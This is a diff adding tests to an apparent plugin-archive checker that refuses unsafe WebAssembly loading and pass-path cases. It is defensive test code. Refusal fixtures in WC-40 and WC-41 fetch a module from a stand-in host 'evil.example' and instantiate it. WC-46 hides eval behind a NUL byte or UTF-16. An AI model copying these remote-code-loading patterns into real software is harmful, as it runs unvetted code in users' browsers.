@@ -218,6 +218,83 @@ describe('WC refusals', () => {
     }
   });
 
+  test('WC-40 R3: an initializer that goes on past the line end is read whole', async () => {
+    const then = "const res = fetch('x.wasm')\n  .then((r) => (r.ok ? r : fetch('https://cdn.example/x.wasm')));\nawait WebAssembly.instantiateStreaming(res);\n";
+    await fails(fixture({ files: { 'main.js': then } }), 'R3 main.js:3:');
+    const or = "const res = fetch('x.wasm')\n  || fetch('https://cdn.example/x.wasm')\nawait WebAssembly.instantiateStreaming(res)\n";
+    await fails(fixture({ files: { 'main.js': or } }), 'R3 main.js:3:');
+    const op = "const res = fetch('x.wasm') ||\n  fetch('https://cdn.example/x.wasm')\nawait WebAssembly.instantiateStreaming(res)\n";
+    await fails(fixture({ files: { 'main.js': op } }), 'R3 main.js:3:');
+  });
+
+  test('WC-41 R3: any other binding or use of a resolved name', async () => {
+    const top = "const r = fetch('x.wasm');\n";
+    for (const js of [
+      'function load(r) { return WebAssembly.instantiateStreaming(r); }\n',
+      'const load = (r) => WebAssembly.instantiateStreaming(r);\n',
+      'const load = r => WebAssembly.instantiateStreaming(r);\n',
+      "for (const r of [fetch('https://evil.example/x.wasm')]) await WebAssembly.instantiateStreaming(r);\n",
+      'try { f(); } catch (r) { await WebAssembly.instantiateStreaming(r); }\n',
+      "[r] = [fetch('https://evil.example/x.wasm')];\nawait WebAssembly.instantiateStreaming(r);\n",
+      "({ r } = { r: fetch('https://evil.example/x.wasm') });\nawait WebAssembly.instantiateStreaming(r);\n",
+      'await WebAssembly.instantiateStreaming(r, { env: { r } });\n',
+    ]) {
+      await fails(fixture({ files: { 'main.js': top + js } }), 'R3 main.js:');
+    }
+  });
+
+  test('WC-44 the built folder must not be the archive\'s folder or hold an unpacked archive', async () => {
+    await fails(fixture({ built: { 'x.wasm': WASM, 'plugin.json': PLUGIN_JSON } }), 'R2: the built folder holds a plugin.json');
+    await fails(fixture({ built: { 'x.wasm': WASM, 'sub/plugin.json': PLUGIN_JSON } }), 'R2: the built folder holds a plugin.json');
+    const f = fixture();
+    const inside = path.join(path.dirname(f.archive), 'built');
+    fs.mkdirSync(inside);
+    fs.writeFileSync(path.join(inside, 'x.wasm'), WASM);
+    await fails({ ...f, built: inside }, 'R2: the built folder and the archive\'s folder overlap');
+    await fails({ ...f, built: path.dirname(f.archive) }, 'R2: the built folder and the archive\'s folder overlap');
+    const g = fixture();
+    const nested = path.join(g.built, 'arc');
+    fs.mkdirSync(nested);
+    fs.copyFileSync(g.archive, path.join(nested, 'archive.zip'));
+    await fails({ ...g, archive: path.join(nested, 'archive.zip') }, 'R2: the built folder and the archive\'s folder overlap');
+  });
+
+  test('WC-45 a script, Worker or import target that is not a code file of the archive', async () => {
+    await fails(fixture({ files: { 'lib.dat': 'x', 'index.html': `${PAGE}<script src="lib.dat"></script>` } }), 'index.html:1: code loaded from outside the archive');
+    await fails(fixture({ files: { 'index.html': `${PAGE}<script src="missing.js"></script>` } }), 'index.html:1: code loaded from outside the archive');
+    await fails(fixture({ files: { 'lib.dat': 'x', 'w.js': "new Worker('lib.dat');\n" } }), 'w.js:1: code loaded from outside the archive');
+    await fails(fixture({ files: { 'lib.dat': 'x', 'w.js': "new Worker(new URL('lib.dat', import.meta.url));\n" } }), 'w.js:1: code loaded from outside the archive');
+    await fails(fixture({ files: { 'lib.dat': 'x', 'w.js': "import x from './lib.dat';\n" } }), 'w.js:1: code loaded from outside the archive');
+    await fails(fixture({ files: { 'lib.dat': 'x', 'w.js': "const m = await import('./lib.dat');\n" } }), 'w.js:1: code loaded from outside the archive');
+    await fails(fixture({ files: { 'lib.dat': 'x', 'w.js': "importScripts('lib.dat');\n" } }), 'w.js:1: code loaded from outside the archive');
+    await fails(fixture({ files: { 'w.js': "importScripts('missing.js');\n" } }), 'w.js:1: code loaded from outside the archive');
+  });
+
+  test('WC-46 a code file in UTF-16 or with a NUL byte', async () => {
+    await fails(fixture({ files: { 'lib.js': Buffer.concat([Buffer.from([0xff, 0xfe]), Buffer.from('eval("1");\n', 'utf16le')]) } }), 'lib.js: UTF-16 or a NUL byte');
+    await fails(fixture({ files: { 'lib.js': Buffer.concat([Buffer.from([0xfe, 0xff]), Buffer.from('x\n')]) } }), 'lib.js: UTF-16 or a NUL byte');
+    await fails(fixture({ files: { 'lib.js': Buffer.concat([Buffer.from([0xff, 0xfe]), Buffer.from('x\n')]) } }), 'lib.js: UTF-16 or a NUL byte');
+    await fails(fixture({ files: { 'lib.js': Buffer.from('export const a = 1;\0eval("1");\n') } }), 'lib.js: UTF-16 or a NUL byte');
+  });
+
+  test('WC-47 a Worker script fetches from its own folder, not the page\'s', async () => {
+    const worker = "self.onmessage = () => {};\nconst response = await fetch('engine/x.wasm');\nawait WebAssembly.instantiateStreaming(response, {});\n";
+    const client = "export const w = new Worker(new URL('worker.js', import.meta.url));\n";
+    await fails(fixture({
+      files: { 'main.js': "import { w } from './engine/client.js';\n", 'x.wasm': null, 'engine/x.wasm': WASM, 'engine/client.js': client, 'engine/worker.js': worker },
+      built: { 'engine/x.wasm': WASM },
+    }), 'R3 engine/worker.js:3:');
+  });
+
+  test('WC-48 a script both a page and a Worker load fetches from the Worker\'s folder too', async () => {
+    const shared = "const { instance } = await WebAssembly.instantiateStreaming(fetch('k.wasm'), {});\nexport default instance;\n";
+    await fails(fixture({
+      files: { 'main.js': "import './shared/s.js';\n", 'x.wasm': null, 'k.wasm': WASM, 'shared/k.wasm': WASM, 'shared/s.js': shared,
+        'w/k.js': "self.onmessage = () => {};\nimportScripts('../shared/s.js');\n" },
+      built: { 'k.wasm': WASM, 'shared/k.wasm': WASM },
+    }), 'R3 shared/s.js:1:');
+  });
+
   test('WC-27 hostile archive names are printed as printable ASCII in code spans', async () => {
     const r = await fails(fixture({ files: { 'a`@owner\u00e9.js': 'eval("1");\n' } }), 'eval');
     assert.ok(!r.stdout.includes('`@owner'), r.stdout);
@@ -263,5 +340,74 @@ describe('WC pass paths', () => {
     assert.equal(lastLine(r.stdout), `WASM-CHECK PASS ${ID}@${V} sha256 ${sha(f.bytes)}`);
     assert.match(r.stdout, /w\/worker\.js:3: /);
     assert.match(r.stdout, /w\/worker\.js:5: /);
+  });
+
+  test('WC-33 a statement with no semicolon ends at a line that does not continue it', async () => {
+    const js = "const r = fetch(\n  'x.wasm',\n)\nconst { instance } = await WebAssembly.instantiateStreaming(r, {})\nexport default instance\n";
+    const r = await check(fixture({ files: { 'main.js': js } }));
+    assert.equal(r.code, 0, r.stdout + r.stderr);
+  });
+
+  test('WC-34 the engine shape: a classic Worker beside its glue and module, created by a non-literal URL', async () => {
+    // The shapes of eve-cyno-desktop packages/dogma-wasm/build/dist, packed under engine/ as a plugin ships them.
+    const client = [
+      'export function createDogmaWasm(opts) {',
+      "  const workerUrl = opts.workerUrl ?? new URL('worker.js', import.meta.url);",
+      '  const createWorker = opts.createWorker ?? ((url) => new Worker(url));',
+      '  return createWorker(workerUrl);',
+      '}',
+      '',
+    ].join('\n');
+    const worker = [
+      "// Next to this file: wasm_exec.js and dogma.wasm. No eval and no blob: the CSP of the plugin page has 'wasm-unsafe-eval' only.",
+      "'use strict';",
+      'const post = (message) => self.postMessage(message);',
+      'self.onmessage = async (e) => { post(await self.dogmaHandle(e.data)); };',
+      '(async () => {',
+      '  try {',
+      "    importScripts('wasm_exec.js');",
+      '    const go = new self.Go();',
+      "    const response = await fetch('dogma.wasm');",
+      '    const { instance } = await WebAssembly.instantiateStreaming(response, go.importObject);',
+      '    go.run(instance);',
+      "  } catch (err) { post({ t: 'fatal', reason: err && err.name === 'CompileError' ? 'compile' : 'start' }); }",
+      '})();',
+      '',
+    ].join('\n');
+    const glue = [
+      '"use strict";',
+      '(() => {',
+      '  globalThis.Go = class {',
+      '    async run(instance) {',
+      '      if (!(instance instanceof WebAssembly.Instance)) {',
+      '        throw new Error("Go.run: WebAssembly.Instance expected");',
+      '      }',
+      '    }',
+      '  };',
+      '})();',
+      '',
+    ].join('\n');
+    const f = fixture({
+      files: {
+        'main.js': "import { createDogmaWasm } from './engine/client.js';\nexport const dogma = createDogmaWasm({});\n", 'x.wasm': null,
+        'engine/client.js': client, 'engine/worker.js': worker, 'engine/wasm_exec.js': glue, 'engine/dogma.wasm': WASM,
+      },
+      built: { 'engine/dogma.wasm': WASM },
+    });
+    const r = await check(f);
+    assert.equal(r.code, 0, r.stdout + r.stderr);
+    assert.equal(lastLine(r.stdout), `WASM-CHECK PASS ${ID}@${V} sha256 ${sha(f.bytes)}`);
+    assert.match(r.stdout, /engine\/worker\.js:10: instantiateStreaming, reads `engine\/dogma\.wasm`/);
+    assert.match(r.stdout, /engine\/client\.js:3: a Worker from a URL that is not a literal/);
+  });
+
+  test('WC-35 a literal Worker target resolves its fetches from its own folder', async () => {
+    const f = fixture({
+      files: { 'main.js': "new Worker('w/k.js');\n", 'w/k.js': "await WebAssembly.instantiateStreaming(fetch('k.wasm'));\n", 'x.wasm': null, 'w/k.wasm': WASM },
+      built: { 'w/k.wasm': WASM },
+    });
+    const r = await check(f);
+    assert.equal(r.code, 0, r.stdout + r.stderr);
+    assert.match(r.stdout, /w\/k\.js:1: instantiateStreaming, reads `w\/k\.wasm`/);
   });
 });
